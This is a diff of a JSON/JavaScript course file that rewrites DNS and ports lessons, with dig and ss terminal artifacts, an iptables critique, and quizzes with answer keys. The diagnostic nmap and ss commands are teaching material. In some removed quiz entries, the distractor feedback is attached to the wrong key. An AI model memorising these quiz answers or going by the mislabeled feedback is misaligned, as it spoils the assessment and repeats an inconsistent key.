-            { q: "Mail to @example.com bounces with 'host not found.' Using the artifact's records, which name must resolve for delivery to work?", o: ["app.example.com — the web tier also accepts inbound relay on port 25", "mail.example.com — the MX record names the host that accepts mail for the domain", "edge.example.net — the CDN fronts SMTP alongside the web traffic", "legacy.example.com — senders cached under the old alias still deliver there"], a: 1, why: "MX points senders at mail.example.com; if that name has no working address record, delivery fails regardless of the web tier.", d: {"0":"Tempting because app.example.com is the busy service — but nothing in the artifact says it accepts mail, and MX decides which NAME senders try, full stop. Follow the MX pointer literally.","2":"This follows the record: MX 10 names mail.example.com as the delivery host, so that name must resolve or delivery fails — regardless of the web tier's health.","3":"Tempting because the CDN fronts everything in modern stacks — but mail routing never consults web-tier aliases; each record type is followed for its own purpose only."} },
-            {"q":"A teammate argues: 'The client connected because DNS said 203.0.113.90 is app.example.com — so the server's identity was verified.' Reusing the identification/authentication distinction from the fundamentals module, what does the claim get wrong?","o":["Nothing — DNS resolution plus a name match is the standard identity proof","DNS resolution only delivers a published claim — a name-to-address mapping; nothing in a lookup proves the responder is who the name suggests, so DNS identifies but does not authenticate","It has the direction backwards: DNS authenticates the client to the server, not the reverse","Authentication applies only to people, never to hosts, so the question is a category error"],"a":1,"why":"A DNS answer is a published claim about names and addresses — the identification layer. Proving the far end IS the named party requires authentication: certificates or host keys, a separate gate. Cache poisoning works precisely because plain DNS never proves identity; it only asserts a mapping that anyone able to poison the cache can rewrite.","d":{"0":"Tempting because name-matching feels like verification — but the artifact's dig output carries records, not proofs; DNSSEC exists precisely because plain answers verify nothing about the responder.","2":"Tempting because 'client authenticates to server' is a real pattern — but direction does not rescue the claim: a lookup in either direction publishes a mapping, and published mappings assert, never prove.","3":"Tempting because authentication vocabulary is taught with humans — but hosts authenticate constantly: TLS certificates, SSH host keys. The AAA gates apply to machines exactly as to people."}},
-          ],
+          "analogy": {
+            "model": "Think of DNS TTL like a printed phone book: once people have a copy on their desk, updating the master list at the office does not change their copy until the old book expires.",
+            "breaks": "Some resolvers ignore very short TTLs or cache negative answers (like 'not found') too, so DNS changes rarely switch over at the exact same second for every user worldwide."
+          },
+          "practice": {
+            "worked": "Look at the dig output: 'app.example.com 300 IN CNAME edge.example.net' and 'edge.example.net 60 IN A 203.0.113.90'. Step 1: Follow the chain from left to right. Step 2: Notice the final IP (203.0.113.90) lives on edge.example.net's A record. Step 3: To move traffic to a new IP, update edge.example.net's A record (or point the CNAME somewhere else).",
+            "step2": "A user says the site is down. You run dig for app.example.com and get status NXDOMAIN, while example.com still resolves fine. What does NXDOMAIN mean?",
+            "step2sol": "NXDOMAIN means 'Non-Existent Domain': the specific name app.example.com does not exist in the DNS zone (it was deleted or misspelled).",
+            "step3": "Emails to user@example.com bounce with 'host not found'. Looking at the artifact's DNS records, which hostname must have a working A record for mail to deliver?",
+            "step3sol": "mail.example.com, because the MX record points mail for example.com to mail.example.com.",
+            "blank": "In two sentences, explain why a clean DNS lookup does not guarantee you are talking to the real server, and name what technology actually verifies the server's identity."
+          },
+          "critique": {
+            "brief": "Someone edited the example.com DNS zone file. One line violates DNS rules and can break company email.",
+            "code": ";; example.com zone file\nexample.com.      IN  CNAME  edge.example.net.\nexample.com.      IN  MX 10  mail.example.com.",
+            "fix": "You cannot place a CNAME record at the zone apex (example.com) alongside other records like MX, NS, or SOA. A CNAME says 'this name is an alias for everything', which conflicts with the MX record and breaks email delivery. Fix: use an A/AAAA record (or provider ALIAS/ANAME) at the apex instead."
+          },
+          "intro": "<p><strong>DNS</strong> (Domain Name System) translates human names like <code>app.example.com</code> into IP addresses like <code>203.0.113.90</code>. Records are cached using a <strong>TTL</strong> (Time To Live, in seconds) so lookups stay fast. Knowing how records chain together helps you debug outages and spot spoofing.</p>",
+          "explain": "<div class=\"explain\"><h4>The DNS record types you must know</h4><ul><li><strong>A</strong>: maps a hostname to an IPv4 address (like <code>203.0.113.90</code>).</li><li><strong>AAAA</strong>: maps a hostname to an IPv6 address.</li><li><strong>CNAME</strong>: creates an alias pointing one name to another name (like <code>app.example.com -> edge.example.net</code>).</li><li><strong>MX</strong>: tells the world which mail server handles email for a domain.</li><li><strong>TXT</strong>: holds text notes, heavily used for email security (SPF, DKIM, DMARC) and domain ownership checks.</li></ul><h4>How resolution and caching work</h4><p>When your browser asks for <code>app.example.com</code>, your recursive resolver follows the chain: CNAME to <code>edge.example.net</code>, then A record to <code>203.0.113.90</code>. Each answer is cached for its <strong>TTL</strong> in seconds. If a name does not exist, DNS returns <strong>NXDOMAIN</strong>.</p><h4>DNS is a directory, not proof of identity</h4><p>Standard DNS only tells you what IP address was published for a name. It does not prove the server at that IP is genuinely who it claims to be. That is why HTTPS uses TLS certificates to verify identity after DNS gives you the IP.</p><h4>Common traps</h4><ul><li>You cannot put a <code>CNAME</code> at the root (apex) of a domain (like <code>example.com</code>) alongside <code>MX</code> or <code>NS</code> records; it breaks mail and zone rules.</li><li>Always check TTLs on every link in a CNAME chain before a migration.</li></ul></div>",
+          "simple": {
+            "title": "Chain ends at an address",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">NAME</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">CNAME</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">A RECORD</text></svg>"
+          },
+          "artifact": {
+            "caption": "dig on app.example.com: a two-hop chain and a failure",
+            "type": "terminal",
+            "body": "$ dig +noall +answer app.example.com\napp.example.com.    300    IN  CNAME  edge.example.net.\nedge.example.net.   60     IN  A      203.0.113.90\n<span class=\"hl\">legacy.example.com. 86400  IN  CNAME  app.example.com.</span>\n$ dig +noall +answer example.com MX\nexample.com.        3600   IN  MX 10  mail.example.com.\n$ dig +noall +answer missing.example.com\n(no answer)\n$ dig missing.example.com | grep status\n;; -&gt;&gt;HEADER&lt;&lt;- opcode: QUERY, status: NXDOMAIN, id: 4021",
+            "notes": "<p><span class=\"an\">Read</span>Resolving app.example.com takes two hops: CNAME to edge.example.net, then that name's A record at 203.0.113.90. The edge A record's TTL of 60 allows fast failover; legacy's 86400 CNAME caches for a full day. NXDOMAIN means the queried name does not exist at all: a different condition from a name that exists with no address.</p>"
+          },
+          "recall": "A = IPv4, CNAME = alias, MX = mail host, TXT = policy/verification. TTL controls cache time. DNS gives an address, not cryptographic proof.",
+          "quiz": [
+            {
+              "q": "You need to move app.example.com off IP 203.0.113.90. Looking at the artifact's DNS chain, which record holds that IP address?",
+              "o": [
+                "The MX record for example.com",
+                "The A record for edge.example.net, where the CNAME chain ends",
+                "The TXT record for example.com",
+                "The CNAME record itself stores the IP directly"
+              ],
+              "a": 1,
+              "why": "app.example.com is a CNAME pointing to edge.example.net, and edge.example.net's A record holds 203.0.113.90.",
+              "d": {
+                "0": "MX records route email, not web traffic for app.example.com.",
+                "2": "TXT records hold text policies like SPF, not web server IPs.",
+                "3": "A CNAME only points to another domain name, never directly to an IP address."
+              }
+            },
+            {
+              "q": "A user reports the site is down. dig returns NXDOMAIN for app.example.com while example.com still works. What happened?",
+              "o": [
+                "The web server crashed with an HTTP 500 error",
+                "The name app.example.com does not exist in DNS (deleted or misspelled)",
+                "The TLS certificate expired",
+                "Port 443 is blocked by the firewall"
+              ],
+              "a": 1,
+              "why": "NXDOMAIN means the DNS server says that hostname does not exist in the zone.",
+              "d": {
+                "0": "An HTTP 500 happens after DNS resolves and the browser connects to the web server.",
+                "2": "TLS certificate errors happen during the HTTPS handshake, after DNS succeeds.",
+                "3": "Firewall blocks cause connection timeouts, not DNS NXDOMAIN responses."
+              }
+            },
+            {
+              "q": "Email to @example.com bounces with 'host not found'. Which hostname from the artifact must resolve to an IP for mail to work?",
+              "o": [
+                "app.example.com",
+                "mail.example.com, because the MX record points mail there",
+                "edge.example.net",
+                "www.example.com"
+              ],
+              "a": 1,
+              "why": "Sending mail servers look up the MX record first, then resolve the hostname it names (mail.example.com).",
+              "d": {
+                "0": "app.example.com is for the web app, not listed in the MX record.",
+                "2": "edge.example.net is the target of the web CNAME, not the mail server.",
+                "3": "www.example.com is not listed as the domain's mail exchanger."
+              }
+            },
+            {
+              "q": "A teammate says, 'DNS returned 203.0.113.90 for app.example.com, so we know the server at that IP is authentic.' What is wrong with that claim?",
+              "o": [
+                "DNS only works for IPv6 addresses",
+                "DNS only returns a published name-to-IP mapping; it does not cryptographically verify the server",
+                "DNS records expire every 1 second",
+                "DNS automatically encrypts the connection once it resolves"
+              ],
+              "a": 1,
+              "why": "DNS is a lookup directory, not an identity check. Spoofed DNS or a hijacked IP can send you to the wrong server unless TLS verifies the certificate.",
+              "d": {
+                "0": "DNS supports both IPv4 (A) and IPv6 (AAAA) records.",
+                "2": "TTLs are set per record (often minutes or hours), and TTL does not provide server authentication.",
+                "3": "DNS resolution does not encrypt your traffic; protocols like TLS do."
+              }
+            }
+          ]
         },
         {
-          id: "ports", title: "Ports & common protocols", mins: 10,
-          puzzle: {"q":"A hardening engineer moved SSH from 22 to 2222 and reported: 'port scans for SSH now come back empty.' A week later the box was probed and the SSH banner was read on the first try:\n$ nmap -p- 203.0.113.50\n2222/tcp open  ssh     OpenSSH 9.2p1 Debian\nWhat did moving the port not do?","hint":"The scan in the output covers which ports? Compare that to what a scanner's DEFAULT profile probes.","answer":"A default scan probes the thousand most common ports and missed 2222 — but any full-range scan enumerates all 65535 ports and found it immediately, banner included. Moving a port is obscurity: it filters lazy scans, it does not remove the service from the internet. This lesson separates what ports mean from what they protect."},
-          analogy: {"model":"A port is an apartment number: the street address (IP) gets the mail to the building; the apartment number (port) decides which door it lands at. Hundreds of residents share one street address because each has a number.","breaks":"Apartment numbers are fixed by the building; ports are claimed dynamically by any process that binds first — 5985 means 'WinRM' only by convention, as the artifact's python squatter proves. And an apartment number tells you nothing about who lives there: an open port names a listener, never a trustworthy service."},
-          practice: {"worked":"Take the artifact's suspicious line: 'tcp LISTEN 0.0.0.0:5985 python3 -m http.server 5985'. Narrate the read: (1) Netid and State — tcp LISTEN: a real listener, not a client connection. (2) Address:port — 0.0.0.0:5985: bound to EVERY interface, so any path into this host reaches it. (3) Process — python3 -m http.server: an unauthenticated file server, not the WinRM the port number suggests. (4) Three independent findings from one line: wrong service on a management-looking port, world-facing bind, no authentication. Signal: always read all three fields — port, bind, process — before judging a listener.","step2":"Now the named lines: 'tcp LISTEN 10.0.4.11:80 nginx'. The binding is decoded (pinned to the LAN address). Complete only the final step: why does that pin NOT prove external users cannot reach this nginx, and which other single control completes the reachability picture?","step2sol":"The bind decides which local interface hears the connection — but a NAT or port-forward rule at the edge can still map a public address to 10.0.4.11:80. The missing control: the perimeter firewall or NAT policy. Binding is necessary, never sufficient, for reachability claims.","step3":"Half-done: remediation of the python squatter is decided (rebind to 127.0.0.1 or remove it). Finish it: give the exact command that proves which process owns the listener, the perimeter change that neutralizes it today without touching the process, and the outside-host check that confirms the fix.","step3sol":"Owner proof: ss -tulpn | grep 5985 — the artifact's own tool and output. Today's neutralization: drop inbound 5985 at the perimeter for everything but admin sources. Outside confirmation: nmap -p 5985 203.0.113.50 from an external vantage must report closed or filtered.","blank":"You are handed the artifact's ss output from a fresh host and asked for a one-paragraph listener review: for EACH of the six lines, state port, bind, process, whether the port number matches the actual service, and the worst external-exposure consequence if the perimeter firewall were wide open. End with the one line you would fix first."},
-          critique: {"brief":"A teammate wrote this firewall pair on web01 'for defense in depth'. One line contradicts the DNS design and will cause intermittent, maddening failures.","code":"# /etc/iptables/rules.v4 - web01 (runs its own resolver, named)\n-A INPUT -p tcp --dport 53 -s 10.0.4.0/24 -j ACCEPT\n-A INPUT -p udp --dport 53 -s 10.0.4.0/24 -j DROP\n# note: \"TCP is for zone transfers only - UDP is the noisy path,\n# and who queries DNS over TCP anyway?\"","fix":"The flaw: DNS switches to TCP 53 whenever a response is large or truncated (and for DNSSEC answers) — clients whose queries need TCP will time out and retry, producing slow, partial resolution exactly for the biggest, most important answers. The assumption that broke it: 'DNS is a UDP protocol with a TCP exception for transfers'; in reality UDP is the fast path and TCP is a required fallback. Fix: allow both transports for 53 from resolver clients, and verify with dig +tcp against a large record."},
-          intro: `<p>A port is a 16-bit number that multiplexes services on one host: <strong>22</strong> SSH, <strong>53</strong> DNS, <strong>80/443</strong> web, <strong>3389</strong> RDP. TCP provides ordered, reliable streams; UDP sends datagrams with no handshake. DNS deliberately uses both — UDP 53 for normal queries, TCP 53 for large or truncated responses — so a firewall that blocks only one produces intermittent failures.</p>`,
-          explain: `<div class="explain"><h4>What a port is</h4><p>An IP address delivers a packet to a host; a 16-bit port delivers it to one process on that host. The address-plus-port pair is a socket, and multiplexing is the whole point: one machine serves SSH, web, and DNS simultaneously because each listens on its own port. Ranges matter: 0-1023 are well-known and system-reserved, 1024-49151 are registered, and 49152-65535 are ephemeral — the client side of every connection you make.</p><h4>TCP versus UDP</h4><p>TCP is a stream with a handshake — SYN, SYN-ACK, ACK — plus sequence numbers, retransmission, and ordered delivery; HTTP, SSH, and SMTP ride it. UDP is a datagram service: fire and forget, no handshake, no ordering; DNS queries, DHCP, VoIP, and game traffic ride it. Some protocols deliberately use both: DNS answers normal queries over UDP 53 and switches to TCP 53 for large or truncated responses, zone transfers, and DNSSEC answers. A firewall that allows only one transport breaks DNS in slow, intermittent, maddening ways.</p><h4>Ports to know cold</h4><ul><li>22 SSH, 53 DNS, 80 HTTP, 443 HTTPS, 445 SMB, 3389 RDP, 5985/5986 WinRM, 3306 MySQL, 5432 PostgreSQL.</li><li>Direction: the server listens on the well-known port; the client connects from an ephemeral one. A scanner reporting port 443 open has found a listener, not a client.</li></ul><h4>Pitfalls and exam traps</h4><ul><li>Binding matters as much as the port: 0.0.0.0 listens on every interface including external-facing ones, while a specific address limits reach — but an upstream firewall or NAT rule can still expose either.</li><li>An open port proves a listener exists and nothing about what it serves; banner grabbing or ss -tulpn names the actual process.</li><li>Moving a service to a non-standard port is obscurity, not security: a full scan enumerates all 65535 ports anyway. It filters noise, it does not stop an attacker.</li></ul></div>`,
-          simple: { title: "Address finds host, port finds service", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="80" y="45" width="280" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="220" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">IP ADDRESS</text><rect x="400" y="45" width="280" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="540" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">PORT = SERVICE</text></svg>` },
-          artifact: {
-            caption: "ss -tulpn on web01 — what is listening",
-            type: "terminal",
-            body: `$ ss -tulpn\nNetid State  Local Address:Port   Process\ntcp   LISTEN 0.0.0.0:22            sshd\nudp   UNCONN 0.0.0.0:53            named      <span class="cm"># normal queries ride UDP 53</span>\ntcp   LISTEN 0.0.0.0:53            named      <span class="cm"># TCP 53 for large/zone answers</span>\ntcp   LISTEN 10.0.4.11:80          nginx\ntcp   LISTEN 10.0.4.11:443         nginx\n<span class="err">tcp   LISTEN 0.0.0.0:5985          python3 -m http.server 5985</span>\n<span class="cm"># 5985 = the WinRM default port; here served by a python http.server</span>`,
-            notes: `<p><span class="an">Read</span>The python3 listener on <strong>5985</strong> — the port admins expect WinRM on — is bound to <strong>0.0.0.0</strong>, every interface, unlike nginx which pins itself to 10.0.4.11. An unauthenticated file server squatting on a management port and bound everywhere is exactly what an external scan surfaces first.</p>`,
+          "id": "ports",
+          "title": "Ports & common protocols",
+          "mins": 10,
+          "puzzle": {
+            "q": "An engineer moved SSH from port 22 to port 2222 and said, 'SSH port scans are empty now.' A week later, attackers still found and brute-forced SSH. Why did changing the port not hide it?",
+            "hint": "Do attackers only check port 22, or do they scan full port ranges and read service banners?",
+            "answer": "Scanners check all common and high ports and read the SSH banner returned when they connect. Moving a port cuts down casual noise, but it is obscurity, not real access control."
           },
-          recall: `22 SSH, 53 DNS (UDP + TCP), 80/443 web, 3389 RDP. TCP = stream with handshake, UDP = fire-and-forget. Binding 0.0.0.0 means every interface hears it.`,
-          quiz: [
-            { q: "An external scanner hits 203.0.113.50:5985 and receives an HTTP response. Using the artifact, what is listening and why is it a finding?", o: ["sshd — the admin moved SSH to 5985 and lost the banner in the move", "A python http.server bound to all interfaces on the WinRM port — unauthenticated file exposure", "nginx — it picked up a second virtual host listening on 5985", "named — the resolver began answering DNS-over-TCP on a fallback port"], a: 1, why: "The ss output names the process and the 0.0.0.0 binding; a stray file server on a management-looking port is exposure, not service.", d: {"0":"Tempting because SSH moving ports is a common hardening story — but the artifact shows sshd still on 22 and the Process column names the actual owner of 5985. Read it before inventing a migration.","2":"This reads all three fields correctly: the process is a python http.server, the bind is 0.0.0.0, and the port is the WinRM default — a stray unauthenticated file server where admins expect a management service.","3":"Tempting because nginx is the host's real web server — but nginx's own lines show 80 and 443 only; do not assign a stray listener to a process that has its own correctly labeled lines."} },
-            { q: "A firewall change blocks UDP but leaves TCP untouched. Which artifact service degrades, and how?", o: ["nginx dies — HTTP cannot traverse a network without UDP keepalives", "DNS partially degrades — most client queries ride UDP 53 while TCP listeners keep working", "Nothing changes — TCP and UDP ports behave identically for every listener", "sshd degrades — SSH transparently falls back to UDP for its keepalives"], a: 1, why: "named listens on both transports, but the overwhelming majority of lookups are UDP; TCP-only DNS produces slow, partial resolution.", d: {"0":"Tempting because HTTP is the loud, obvious service — but HTTP rides TCP 80/443, which the change leaves untouched; nginx keeps working. Find which artifact service actually binds UDP before predicting the casualty.","2":"This matches the design: named listens on both transports, most lookups ride UDP 53, and TCP-only DNS produces slow, partial resolution — the intermittent failure the lesson warns about.","3":"Tempting because 'TCP and UDP ports look identical in ss' — but they differ materially: no handshake, no ordering, separate listener state. The artifact itself lists named under both netids."} },
-            { q: "You must verify nginx accepts connections only from the LAN. Which artifact lines prove its binding, and why is that not the whole story?", o: ["The nginx lines show 10.0.4.11:80 and :443 — LAN-only binding; the WAN firewall still decides external reach", "The 0.0.0.0:53 line — nginx shares the resolver's binding on every interface", "The 5985 line — that is nginx's administrative listener with its own ACL", "None — ss reports process names only and cannot show bind addresses"], a: 0, why: "Binding to 10.0.4.11 restricts the local listener, but an external address can still be NATed to it; the firewall completes the picture.", d: {"1":"This is the layered answer: the bind restricts the local listener to the LAN address, and the WAN firewall or NAT policy still decides external reach — binding is necessary, not sufficient.","2":"Tempting because both lines start with 0.0.0.0 or an address — but the 0.0.0.0:53 line belongs to named, not nginx; the Process column separates them. Never let a shared bind address imply shared ownership.","3":"Tempting because 5985 has a management reputation — but that line is the python http.server; nginx has no administrative listener in the artifact. The port's reputation belongs to a different process here."} },
-            {"q":"The team fixes the python squatter two ways: rebinds it to 127.0.0.1 AND adds a perimeter rule denying external 5985. Classifying with the control-family and defense-in-depth ideas from the fundamentals module, what did the pair accomplish?","o":["Redundancy — two identical technical controls doing the same job in the same place","Layering — two technical controls at different enforcement points, so one failing (or one host being reconfigured) leaves the other standing","Family diversification — one technical control plus one physical control","Nothing — one of the two changes always makes the other moot"],"a":1,"why":"Both are technical controls, but they enforce at different points — the process's own bind versus the perimeter. Defense in depth is about independent failure modes, not different families: if an operator later rebinds the service to 0.0.0.0, the perimeter rule still holds, and vice versa.","d":{"0":"Tempting because the two changes do overlap in effect — but they are not identical: one lives in the process configuration, one in network policy. Redundancy against the same failure means two copies of the same rule in the same place.","2":"Tempting because 'different families' is the defense-in-depth slogan — but both changes are enforced by systems; no policy or door is involved. Same family, different enforcement point: that independence is what the design actually requires.","3":"Tempting because two controls for one port feels wasteful — but neither subsumes the other: the bind protects against local host misconfigurations, the perimeter against network-path ones. They fail independently, which is the entire point."}},
-          ],
-        },
+          "analogy": {
+            "model": "Think of a port like an apartment number: the IP address gets the letter to the building, and the port number puts it in the right mailbox (port 22 for SSH, port 443 for HTTPS, port 53 for DNS).",
+            "breaks": "Any program can listen on any port if it has permission. Seeing port 5985 open does not guarantee WinRM is running there; someone could have started a Python web server on that port."
+          },
+          "practice": {
+            "worked": "Look at the ss -tulpn line for port 5985: 'tcp LISTEN 0.0.0.0:5985 python3'. Step 1: Port 5985 is normally WinRM, but the actual process is python3 (likely a quick python http.server someone forgot to stop). Step 2: It is bound to 0.0.0.0, meaning all interfaces. Result: an accidental, unauthenticated web server is exposed on the network.",
+            "step2": "A firewall rule accidentally blocks all UDP traffic while leaving TCP open. Looking at the ss output, which service breaks for most users and why?",
+            "step2sol": "DNS (named on UDP 53) degrades. Standard client DNS lookups use UDP port 53, so blocking UDP breaks normal name resolution even if TCP 53 stays open.",
+            "step3": "You want to confirm nginx only listens on the internal LAN. Which lines in the artifact show nginx's bind address, and what else still controls external reach?",
+            "step3sol": "The nginx lines show 10.0.4.11:80 and 10.0.4.11:443 (LAN IP only). Even so, you must still check the perimeter firewall and NAT rules to confirm nothing forwards external traffic to 10.0.4.11.",
+            "blank": "List the three bind address types (127.0.0.1, a specific LAN IP, and 0.0.0.0) and explain in one short sentence each who can reach a service bound to them."
+          },
+          "critique": {
+            "brief": "Someone wrote an iptables firewall rule for web01, which runs its own DNS resolver (named). Spot why DNS breaks.",
+            "code": "# /etc/iptables/rules.v4 - web01 (runs its own resolver, named)\n-A INPUT -p tcp --dport 53 -s 10.0.4.0/24 -j ACCEPT\n-A INPUT -p udp -j DROP",
+            "fix": "The rules allow TCP port 53 but drop ALL UDP traffic. Most DNS queries from clients use UDP port 53, so normal DNS lookups will time out. Fix: add an explicit allow rule for UDP port 53 from 10.0.4.0/24 before dropping other UDP traffic."
+          },
+          "intro": "<p>An IP address gets traffic to the right computer; a <strong>port number</strong> (1 to 65535) delivers it to the right program on that computer. Checking which programs are listening (using <code>ss -tulpn</code>) and which IP they bind to (<code>127.0.0.1</code> local-only vs. <code>0.0.0.0</code> all interfaces) is one of the fastest ways to spot unintended exposure.</p>",
+          "explain": "<div class=\"explain\"><h4>Common ports to recognize on sight</h4><ul><li><strong>22/TCP</strong>: SSH (remote shell login)</li><li><strong>53/UDP &amp; TCP</strong>: DNS (standard lookups use UDP; large answers and zone transfers use TCP)</li><li><strong>80/TCP</strong>: HTTP (unencrypted web)</li><li><strong>443/TCP</strong>: HTTPS (encrypted web)</li><li><strong>3306/TCP</strong>: MySQL database | <strong>3389/TCP</strong>: RDP (Windows Remote Desktop)</li></ul><h4>Reading bind addresses in ss -tulpn</h4><p>The address before the colon tells you who can reach the listener:</p><ul><li><code>127.0.0.1:port</code>: loopback only (only programs on the same machine can connect).</li><li><code>10.0.4.11:port</code>: bound to one specific interface (for example, the internal LAN).</li><li><code>0.0.0.0:port</code>: bound to <strong>every</strong> network interface on the machine (local, LAN, and public if present).</li></ul><h4>Common traps</h4><ul><li>Never guess what is running from the port number alone. Always check the process name (<code>-p</code> in <code>ss -tulpn</code>) or service banner.</li><li>Blocking UDP 53 while leaving TCP 53 open still breaks normal DNS, because most clients query over UDP first.</li></ul></div>",
+          "simple": {
+            "title": "Address finds host, port finds service",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"80\" y=\"45\" width=\"280\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"220\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">IP ADDRESS</text><rect x=\"400\" y=\"45\" width=\"280\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"540\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">PORT = SERVICE</text></svg>"
+          },
+          "artifact": {
+            "caption": "ss -tulpn on web01: what is listening",
+            "type": "terminal",
+            "body": "$ ss -tulpn\nNetid State  Local Address:Port   Process\ntcp   LISTEN 0.0.0.0:22            sshd\nudp   UNCONN 0.0.0.0:53            named      <span class=\"cm\"># normal queries ride UDP 53</span>\ntcp   LISTEN 0.0.0.0:53            named      <span class=\"cm\"># TCP 53 for large/zone answers</span>\ntcp   LISTEN 10.0.4.11:80          nginx\ntcp   LISTEN 10.0.4.11:443         nginx\n<span class=\"err\">tcp   LISTEN 0.0.0.0:5985          python3 -m http.server 5985</span>\n<span class=\"cm\"># 5985 = the WinRM default port; here served by a python http.server</span>",
+            "notes": "<p><span class=\"an\">Read</span>The python3 listener on <strong>5985</strong>: the port admins expect WinRM on: is bound to <strong>0.0.0.0</strong>, every interface, unlike nginx which pins itself to 10.0.4.11. An unauthenticated file server squatting on a management port and bound everywhere is exactly what an external scan surfaces first.</p>"
+          },
+          "recall": "IP = host, port = program. 127.0.0.1 = local only, specific IP = one interface, 0.0.0.0 = everywhere. Verify the process, not just the port.",
+          "quiz": [
+            {
+              "q": "An external scanner hits 203.0.113.50:5985 and gets an HTTP page back. Based on the ss -tulpn artifact, what is actually answering?",
+              "o": [
+                "Windows WinRM, because port 5985 is reserved for Windows",
+                "A python3 HTTP server bound to 0.0.0.0 (all interfaces) on port 5985",
+                "nginx serving a backup admin page",
+                "sshd running in HTTP fallback mode"
+              ],
+              "a": 1,
+              "why": "The process column shows python3 listening on 0.0.0.0:5985. Never assume a port number guarantees which program is running.",
+              "d": {
+                "0": "Port numbers are conventions, not locks; this Linux host is running python3 on 5985, not WinRM.",
+                "2": "nginx in the artifact is only bound to 10.0.4.11 on ports 80 and 443.",
+                "3": "sshd is listening on port 22 and does not serve HTTP pages."
+              }
+            },
+            {
+              "q": "A firewall change blocks UDP traffic while leaving TCP open. Which service in the artifact breaks for most clients?",
+              "o": [
+                "SSH on port 22, because SSH requires UDP",
+                "DNS (named), because standard DNS queries use UDP port 53",
+                "nginx on port 443, because HTTPS only uses UDP",
+                "None: all internet services run on TCP"
+              ],
+              "a": 1,
+              "why": "Standard DNS lookups use UDP port 53, so blocking UDP breaks normal DNS resolution.",
+              "d": {
+                "0": "SSH runs over TCP port 22, not UDP.",
+                "2": "Standard HTTPS runs over TCP port 443 (though HTTP/3 can use QUIC/UDP, TCP 443 still works).",
+                "3": "DNS, DHCP, NTP, and many VPNs rely on UDP."
+              }
+            },
+            {
+              "q": "You need to confirm nginx only accepts connections from the internal LAN. Which artifact lines check its binding, and what else matters?",
+              "o": [
+                "nginx binds to 10.0.4.11:80 and :443 (LAN IP only), and the perimeter firewall/NAT still controls external access",
+                "The 0.0.0.0:53 line proves nginx is LAN-only",
+                "The 127.0.0.1 line proves nginx is reachable from the whole LAN",
+                "Port 443 automatically blocks non-LAN traffic"
+              ],
+              "a": 0,
+              "why": "Binding to 10.0.4.11 restricts the local listener to the LAN interface, while perimeter firewall/NAT rules confirm nothing forwards external traffic to it.",
+              "d": {
+                "1": "0.0.0.0:53 is named (DNS) listening on all interfaces, not nginx.",
+                "2": "127.0.0.1 is loopback (same machine only), not reachable from other LAN hosts.",
+                "3": "Port numbers never enforce network boundaries on their own."
+              }
+            },
+            {
+              "q": "The team fixes the exposed python3 server two ways: they rebind it to 127.0.0.1 AND block port 5985 at the perimeter firewall. What security principle is this?",
+              "o": [
+                "Security through obscurity",
+                "Defense in depth (layering two controls so one mistake does not expose the service)",
+                "Risk transfer",
+                "Non-repudiation"
+              ],
+              "a": 1,
+              "why": "Combining host binding (127.0.0.1) with a firewall block gives you two independent layers of protection.",
+              "d": {
+                "0": "Obscurity means hiding a service without blocking access (like moving SSH to another port); here access is actually blocked.",
+                "2": "Risk transfer shifts financial impact to another party, like buying insurance.",
+                "3": "Non-repudiation proves who took an action using logs and signatures."
+              }
+            }
+          ]
+        }
       ],
-      challenge: [
-        { q: "A capture on the web server shows client SYNs arriving but no SYN-ACKs leaving, while HTTP access logs are silent. At which layer do you open the ticket?", ctx: `12:41:07.881203 IP 10.0.0.23.51244 > 10.0.4.11.80: Flags [S], seq 82111, win 64240\n(no replies observed)`, o: ["Layer 7 — the application must be crashing on every request", "Layer 4 — the transport handshake fails before any application code runs", "Layer 2 — the client frames must carry wrong MAC addresses", "Layer 6 — TLS negotiation is failing between the two endpoints"], a: 1, why: "No SYN-ACK means the TCP handshake never completes; HTTP and TLS never get a chance to fail, so the fault is transport-layer reachability.", d: {"0":"Tempting because the app is the thing that is 'down' — but if the application were crashing on requests, handshakes would complete and then fail; the capture shows the conversation never reached the app.","2":"This is the layer discipline the module teaches: no SYN-ACK means the TCP handshake never completes, so HTTP and TLS never get a chance to fail — open the ticket at layer 4.","3":"Tempting because MAC trouble is a classic cause — but wrong MACs would stop the SYNs from arriving; the capture shows them arriving. Follow the packet to the last point it was observed."} },
